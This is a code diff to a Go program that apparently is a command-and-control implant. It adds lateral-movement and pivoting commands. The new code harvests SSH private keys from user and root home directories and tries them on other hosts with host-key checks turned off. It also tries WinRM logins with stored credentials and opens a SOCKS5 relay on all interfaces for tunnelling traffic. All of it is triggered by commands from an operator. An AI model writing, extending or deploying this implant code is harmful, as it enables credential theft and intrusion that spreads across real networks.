@@ -48,6 +48,8 @@ var discoverHostsOnce sync.Once
 var results_portscan map[string][]int
 var proxyCancelFuncs = make(map[string]context.CancelFunc)
 var proxyMutex sync.Mutex
+var socksCancelFuncs = make(map[string]context.CancelFunc)
+var socksMutex sync.Mutex
 var GlobalIP string = ""
 var simulationFailed bool
 var getipFailed bool
@@ -302,6 +304,188 @@ func stopProxy(listenAddr string, lazyconf LazyDataType) error {
     if lazyconf.DebugImplant == "True" {
         fmt.Printf("[INFO] Proxy stopped on %s\n", listenAddr)
     }
+    return nil
+}
+
+func candidateSSHKeys() []string {
+    home, _ := os.UserHomeDir()
+    bases := []string{home + "/.ssh", "/root/.ssh", "/home/*/.ssh"}
+    names := []string{"id_rsa", "id_ed25519", "id_ecdsa", "id_dsa"}
+    keys := make([]string, 0)
+    for _, base := range bases {
+        for _, name := range names {
+            matches, _ := filepath.Glob(base + "/" + name)
+            keys = append(keys, matches...)
+        }
+    }
+    return keys
+}
+
+func lateralLinux(target string, lazyconf LazyDataType) string {
+    users := []string{"root", os.Getenv("USER"), "ubuntu"}
+    for _, user := range users {
+        if user == "" {
+            continue
+        }
+        for _, key := range candidateSSHKeys() {
+            out, err := exec.Command("ssh",
+                "-o", "BatchMode=yes",
+                "-o", "StrictHostKeyChecking=no",
+                "-o", "UserKnownHostsFile=/dev/null",
+                "-o", "ConnectTimeout=5",
+                "-i", key,
+                user+"@"+target, "id").CombinedOutput()
+            if err == nil && strings.Contains(string(out), "uid=") {
+                return fmt.Sprintf("LATERAL_OK %s ssh:%s", target, user)
+            }
+        }
+    }
+    out, err := exec.Command("ssh",
+        "-o", "BatchMode=yes",
+        "-o", "StrictHostKeyChecking=no",
+        "-o", "UserKnownHostsFile=/dev/null",
+        "-o", "ConnectTimeout=5",
+        target, "id").CombinedOutput()
+    if err == nil && strings.Contains(string(out), "uid=") {
+        return "LATERAL_OK " + target + " ssh:default"
+    }
+    return "LATERAL_FAIL " + target + " no-ssh-access"
+}
+
+func lateralWindows(target string, lazyconf LazyDataType) string {
+    if USERNAME == "" || PASSWORD == "" {
+        return "LATERAL_FAIL " + target + " no-credentials"
+    }
+    out, err := exec.Command("winrs", "-r:"+target, "-u:"+USERNAME, "-p:"+PASSWORD, "whoami").CombinedOutput()
+    if err == nil && strings.TrimSpace(string(out)) != "" {
+        return "LATERAL_OK " + target + " winrm"
+    }
+    return "LATERAL_FAIL " + target + " no-winrm"
+}
+
+func handleLateral(target string, lazyconf LazyDataType) string {
+    target = strings.TrimSpace(target)
+    parsed := net.ParseIP(target)
+    if parsed == nil || parsed.To4() == nil {
+        return "LATERAL_FAIL " + target + " invalid-target"
+    }
+    if runtime.GOOS == "windows" {
+        return lateralWindows(target, lazyconf)
+    }
+    return lateralLinux(target, lazyconf)
+}
+
+func handleSocks5Client(conn net.Conn) {
+    defer conn.Close()
+    conn.SetDeadline(time.Now().Add(30 * time.Second))
+    buf := make([]byte, 512)
+    if _, err := io.ReadFull(conn, buf[:2]); err != nil {
+        return
+    }
+    if buf[0] != 0x05 {
+        return
+    }
+    if _, err := io.ReadFull(conn, buf[:int(buf[1])]); err != nil {
+        return
+    }
+    if _, err := conn.Write([]byte{0x05, 0x00}); err != nil {
+        return
+    }
+    if _, err := io.ReadFull(conn, buf[:4]); err != nil {
+        return
+    }
+    if buf[0] != 0x05 || buf[1] != 0x01 {
+        conn.Write([]byte{0x05, 0x07, 0x00, 0x01, 0, 0, 0, 0, 0, 0})
+        return
+    }
+    var host string
+    switch buf[3] {
+    case 0x01:
+        if _, err := io.ReadFull(conn, buf[:4]); err != nil {
+            return
+        }
+        host = net.IP(buf[:4]).String()
+    case 0x03:
+        if _, err := io.ReadFull(conn, buf[:1]); err != nil {
+            return
+        }
+        length := int(buf[0])
+        if _, err := io.ReadFull(conn, buf[:length]); err != nil {
+            return
+        }
+        host = string(buf[:length])
+    case 0x04:
+        if _, err := io.ReadFull(conn, buf[:16]); err != nil {
+            return
+        }
+        host = net.IP(buf[:16]).String()
+    default:
+        conn.Write([]byte{0x05, 0x08, 0x00, 0x01, 0, 0, 0, 0, 0, 0})
+        return
+    }
+    if _, err := io.ReadFull(conn, buf[:2]); err != nil {
+        return
+    }
+    port := int(buf[0])<<8 | int(buf[1])
+    target, err := net.DialTimeout("tcp", net.JoinHostPort(host, strconv.Itoa(port)), 10*time.Second)
+    if err != nil {
+        conn.Write([]byte{0x05, 0x05, 0x00, 0x01, 0, 0, 0, 0, 0, 0})
+        return
+    }
+    defer target.Close()
+    if _, err := conn.Write([]byte{0x05, 0x00, 0x00, 0x01, 0, 0, 0, 0, 0, 0}); err != nil {
+        return
+    }
+    conn.SetDeadline(time.Time{})
+    done := make(chan struct{}, 2)
+    go func() {
+        io.Copy(target, conn)
+        done <- struct{}{}
+    }()
+    go func() {
+        io.Copy(conn, target)
+        done <- struct{}{}
+    }()
+    <-done
+}
+
+func startSocks5(listenAddr string, lazyconf LazyDataType) (string, error) {
+    ctx, cancel := context.WithCancel(context.Background())
+    socksMutex.Lock()
+    socksCancelFuncs[listenAddr] = cancel
+    socksMutex.Unlock()
+    listener, err := net.Listen("tcp", listenAddr)
+    if err != nil {
+        return "", err
+    }
+    go func() {
+        defer globalRecover()
+        defer listener.Close()
+        for {
+            select {
+            case <-ctx.Done():
+                return
+            default:
+                conn, err := listener.Accept()
+                if err != nil {
+                    continue
+                }
+                go handleSocks5Client(conn)
+            }
+        }
+    }()
+    return listenAddr, nil
+}
+
+func stopSocks5(listenAddr string, lazyconf LazyDataType) error {
+    socksMutex.Lock()
+    defer socksMutex.Unlock()
+    cancel, exists := socksCancelFuncs[listenAddr]
+    if !exists {
+        return fmt.Errorf("no socks server running on %s", listenAddr)
+    }
+    cancel()
+    delete(socksCancelFuncs, listenAddr)
     return nil
 }
 func GetUsefulSoftware() ([]string, error) {
@@ -2207,6 +2391,30 @@ func main() {
                             fmt.Printf("[INFO] Proxy stopped on %s\n", listenAddr)
                         }
                     }
+                case strings.HasPrefix(command, "lateral:"):
+                    target := strings.TrimSpace(strings.TrimPrefix(command, "lateral:"))
+                    message := handleLateral(target, lazyconf)
+                    handleResponse(ctx, command, message, lazyconf, currentPortScanResults)
+                case strings.HasPrefix(command, "socks:"):
+                    portText := strings.TrimSpace(strings.TrimPrefix(command, "socks:"))
+                    portText = strings.TrimPrefix(portText, "0.0.0.0:")
+                    portText = strings.TrimPrefix(portText, "127.0.0.1:")
+                    listenAddr := "0.0.0.0:" + portText
+                    message := ""
+                    if _, err := startSocks5(listenAddr, lazyconf); err != nil {
+                        message = fmt.Sprintf("SOCKS_FAIL %s %v", portText, err)
+                    } else {
+                        message = "SOCKS_READY " + portText
+                    }
+                    handleResponse(ctx, command, message, lazyconf, currentPortScanResults)
+                case strings.HasPrefix(command, "stop_socks:"):
+                    portText := strings.TrimSpace(strings.TrimPrefix(command, "stop_socks:"))
+                    portText = strings.TrimPrefix(portText, "0.0.0.0:")
+                    message := "SOCKS_STOPPED " + portText
+                    if err := stopSocks5("0.0.0.0:"+portText, lazyconf); err != nil {
+                        message = fmt.Sprintf("SOCKS_FAIL %s %v", portText, err)
+                    }
+                    handleResponse(ctx, command, message, lazyconf, currentPortScanResults)
                 case strings.HasPrefix(command, "portscan:"):
                     timeout := 2 * time.Second
                     currentPortScanResults = PortScanner(discoveredLiveHosts + ", " + lazyconf.Rhost, lazyconf.Ports, timeout) 
